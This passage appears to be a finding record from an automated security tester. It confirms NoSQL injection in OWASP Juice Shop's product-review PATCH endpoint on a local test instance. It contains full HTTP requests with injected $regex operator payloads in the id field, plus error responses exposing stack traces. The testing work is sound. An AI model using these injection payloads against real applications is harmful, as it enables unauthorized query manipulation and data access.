+    file: evidence/T-062-f8293d146db101eb-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/rest/products/1/reviews as account-1
+        → 200, 369 bytes
+      decisive: false
+    - step: 4
+      line: http_request PATCH http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 500, 2673 bytes
+      decisive: false
+    - step: 8
+      line: http_request PATCH http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 500, 2673 bytes
+      decisive: true
+    - step: 9
+      line: http_request PATCH http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 200, 41 bytes
+      decisive: true
+    - step: 10
+      line: http_request PATCH http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 500, 2673 bytes
+      decisive: true
+    - step: 11
+      line: http_request PATCH http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 200, 41 bytes
+      decisive: true
+    shown:
+    - step: 8
+      request: 'PATCH /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 64
+
+        content-type: application/json
+
+
+        {"message":"vrfcd43c3bd","id":{"$regex":"(vrfcd43c3bd4b5cd3c4"}}'
+      elapsed_ms: 10
+      response: "HTTP/1.1 500 Internal Server Error\naccess-control-allow-origin:\
+        \ *\nx-content-type-options: nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy:\
+        \ payment=(self)\nx-recruiting: /#/jobs\ncontent-type: text/html; charset=utf-8\n\
+        vary: Accept-Encoding\ncontent-encoding: gzip\ndate: Mon, 21 Dec 2026 16:50:34\
+        \ GMT\nconnection: keep-alive\nkeep-alive: timeout=5\ntransfer-encoding: chunked\n\
+        \n<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>SyntaxError: Invalid\
+        \ regular expression: /(vrfcd43c3bd4b5cd3c4/: Unterminated group</title>\n\
+        \    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n\
+        \  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\"\
+        , \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%,\
+        \ from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top,\
+        \ #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing:\
+        \ antialiased;\n}\nh1, h2 {\n  font-size: 22px;\n  color: #343434;\n}\nh1\
+        \ em, h2 em {\n  padding: 0 5px;\n  font-weight: normal;\n}\nh1 {\n  font-size:\
+        \ 60px;\n}\nh2 {\n  margin-top: 10px;\n}\nul li {\n  list-style: none;\n}\n\
+        #stacktrace {\n  margin-left: 60px;\n}\n</style>\n  </head>\n  <body>\n  \
+        \  <div id=\"wrapper\">\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\n\
+        \      <h2><em>500</em> SyntaxError: Invalid regular expression: /(vrfcd43c3bd4b5cd3c4/:\
+        \ Unterminated group</h2>\n      <ul id=\"stacktrace\"><li> &nbsp; &nbsp;at\
+        \ new RegExp (&lt;anonymous&gt;)</li><li> &nbsp; &nbsp;at Object.compileElementSelector\
+        \ (/juice-shop/node_modules/marsdb/dist/DocumentMatcher.js:763:18)</li><li>\
+        \ &nbsp; &nbsp;at /juice-shop/node_modules/marsdb/dist/DocumentMatcher.js:353:76</li><li>\
+        \ &nbsp; &nbsp;at fastForEachObject (/juice-shop/node_modules/fast.js/object/forEach.js:21:5)</li><li>\
+        \ &nbsp; &nbsp;at fastForEach (/juice-shop/node_modules/fast.js/forEach.js:20:12)</li><li>\
+        \ &nbsp; &nbsp;at operatorBranchedMatcher (/\n[… characters 1 to 1500 shown\
+        \ of a 2673-byte answer; full response in evidence/T-062-f8293d146db101eb-poc.har]"
+      role: attack
+      role_label: Send id as unbalanced $regex operator
+      request_excerpt: 'PATCH /rest/products/reviews HTTP/1.1
+
+
+        {"message":"vrfcd43c3bd",⟦"id":{"$regex":"(vrfcd43c3bd4b5cd3c4"}⟧}'
+      response_excerpt: 'HTTP/1.1 500 Internal Server Error
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: engine error'
+      - '⟦"id":{"$regex":"(vrfcd43c3bd4b5cd3c4"}⟧: Unbalanced regex syntax injected
+        into id causes a parser failure'
+      withheld: true
+    - step: 9
+      request: 'PATCH /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 63
+
+        content-type: application/json
+
+
+        {"message":"vrfcd43c3bd","id":{"$regex":"vrfcd43c3bd4b5cd3c4"}}'
+      elapsed_ms: 9
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 41
+
+        etag: W/"29-K4uVFG/o6cHmr1L6jiCXlI9gvLE"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:50:35 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"modified":0,"original":[],"updated":[]}'
+      role: control
+      role_label: Send id as balanced $regex operator (same content, valid syntax)
+      request_excerpt: 'PATCH /rest/products/reviews HTTP/1.1
+
+
+        {"message":"vrfcd43c3bd",⟦"id":{"$regex":"vrfcd43c3bd4b5cd3c4"}⟧}'
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: no engine error'
+      - '⟦"id":{"$regex":"vrfcd43c3bd4b5cd3c4"}⟧: Balanced payload accepted, confirming
+        id is parsed as code'
+      withheld: true
+    - step: 10
+      request: 'PATCH /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 64
+
+        content-type: application/json
+
+
+        {"message":"vrfcd43c3bd","id":{"$regex":"(vrfcd43c3bd4b5cd3c4"}}'
+      elapsed_ms: 8
+      response: "HTTP/1.1 500 Internal Server Error\naccess-control-allow-origin:\
+        \ *\nx-content-type-options: nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy:\
+        \ payment=(self)\nx-recruiting: /#/jobs\ncontent-type: text/html; charset=utf-8\n\
+        vary: Accept-Encoding\ncontent-encoding: gzip\ndate: Mon, 21 Dec 2026 16:50:35\
+        \ GMT\nconnection: keep-alive\nkeep-alive: timeout=5\ntransfer-encoding: chunked\n\
+        \n<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>SyntaxError: Invalid\
+        \ regular expression: /(vrfcd43c3bd4b5cd3c4/: Unterminated group</title>\n\
+        \    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n\
+        \  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\"\
+        , \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%,\
+        \ from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top,\
+        \ #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing:\
+        \ antialiased;\n}\nh1, h2 {\n  font-size: 22px;\n  color: #343434;\n}\nh1\
+        \ em, h2 em {\n  padding: 0 5px;\n  font-weight: normal;\n}\nh1 {\n  font-size:\
+        \ 60px;\n}\nh2 {\n  margin-top: 10px;\n}\nul li {\n  list-style: none;\n}\n\
+        #stacktrace {\n  margin-left: 60px;\n}\n</style>\n  </head>\n  <body>\n  \
+        \  <div id=\"wrapper\">\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\n\
+        \      <h2><em>500</em> SyntaxError: Invalid regular expression: /(vrfcd43c3bd4b5cd3c4/:\
+        \ Unterminated group</h2>\n      <ul id=\"stacktrace\"><li> &nbsp; &nbsp;at\
+        \ new RegExp (&lt;anonymous&gt;)</li><li> &nbsp; &nbsp;at Object.compileElementSelector\
+        \ (/juice-shop/node_modules/marsdb/dist/DocumentMatcher.js:763:18)</li><li>\
+        \ &nbsp; &nbsp;at /juice-shop/node_modules/marsdb/dist/DocumentMatcher.js:353:76</li><li>\
+        \ &nbsp; &nbsp;at fastForEachObject (/juice-shop/node_modules/fast.js/object/forEach.js:21:5)</li><li>\
+        \ &nbsp; &nbsp;at fastForEach (/juice-shop/node_modules/fast.js/forEach.js:20:12)</li><li>\
+        \ &nbsp; &nbsp;at operatorBranchedMatcher (/\n[… characters 1 to 1500 shown\
+        \ of a 2673-byte answer; full response in evidence/T-062-f8293d146db101eb-poc.har]"
+      role: outcome
+      role_label: Repeat unbalanced probe confirms engine error reproducibly
+      request_excerpt: 'PATCH /rest/products/reviews HTTP/1.1
+
+
+        {"message":"vrfcd43c3bd","id":{"$regex":"(vrfcd43c3bd4b5cd3c4"}}'
+      response_excerpt: 'HTTP/1.1 500 Internal Server Error
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: engine error'
+      withheld: true
+    - step: 11
+      request: 'PATCH /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 63
+
+        content-type: application/json
+
+
+        {"message":"vrfcd43c3bd","id":{"$regex":"vrfcd43c3bd4b5cd3c4"}}'
+      elapsed_ms: 7
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 41
+
+        etag: W/"29-K4uVFG/o6cHmr1L6jiCXlI9gvLE"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:50:35 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"modified":0,"original":[],"updated":[]}'
+      role: outcome
+      role_label: Repeat balanced probe confirms no engine error reproducibly
+      request_excerpt: 'PATCH /rest/products/reviews HTTP/1.1
+
+
+        {"message":"vrfcd43c3bd","id":{"$regex":"vrfcd43c3bd4b5cd3c4"}}'
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: no engine error'
+      withheld: true
+    presentation:
+      composed_by: test-agent
+      summary: 'id is passed unsanitized into the MongoDB filter: an unbalanced $regex
+        causes a backend engine error (500) while the identical but syntactically
+        balanced $regex is accepted (200), proving id is parsed as a query operator,
+        not a literal value.'
+      left_out:
+      - the excerpt of step 8, whose answer is withheld or not kept
+      - the excerpt of step 9, whose answer is withheld or not kept
+      - the excerpt of step 10, whose answer is withheld or not kept
+      - the excerpt of step 11, whose answer is withheld or not kept
+    why:
+      lead: NoSQL injection through id, because only a syntax break in id makes the
+        backend fail with an engine error.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: Only the syntax break raised a backend engine error, its balanced counterpart
+          did not, so the backend parses the input as code.
+      - ok: true
+        name: All steps
+        text: 'balanced ''$regex'', steps 9, 11: no engine error; syntax break ''$regex'',
+          steps 8, 10: engine error.'
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning:
+  - step: 3
+    path: /rest/products/reviews
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 7
+    path: /rest/products/reviews
+    hypothesis: The id field in PATCH /rest/products/reviews is passed unsanitized
+      into the MongoDB filter; sending unbalanced vs balanced $regex syntax should
+      show a breaking engine error only for the unbalanced form, confirming injection
+      into the filter.
+  evidence_review:
+    status: clear
+    rounds: 1
+    reviews: 2
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-062-f8293d146db101eb-review-update-lacks-ownership-check-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations:
+    - variant: T-062-f8293d146db101eb
+      explanation: Rebuilt the PoC presentation from the recorded request/response
+        excerpts for steps 8-11, which show the id field being parsed as a MongoDB
+        $regex operator rather than a literal value. No application screenshot exists
+        for this API-only finding, so page is left null.
+      quotes:
+      - step: 8
+        part: request
+        text: '{"message":"vrfcd43c3bd","id":{"$regex":"(vrfcd43c3bd4b5cd3c4"}}'
+      - step: 9
+        part: request
+        text: '{"message":"vrfcd43c3bd","id":{"$regex":"vrfcd43c3bd4b5cd3c4"}}'
+      - step: 8
+        part: response
+        text: HTTP/1.1 500 Internal Server Error
+    variants:
+    - T-062-f8293d146db101eb
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: routes/updateProductReviews.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-21T16:49:59.736561Z'
+    finished: '2026-12-21T16:50:50.808664Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
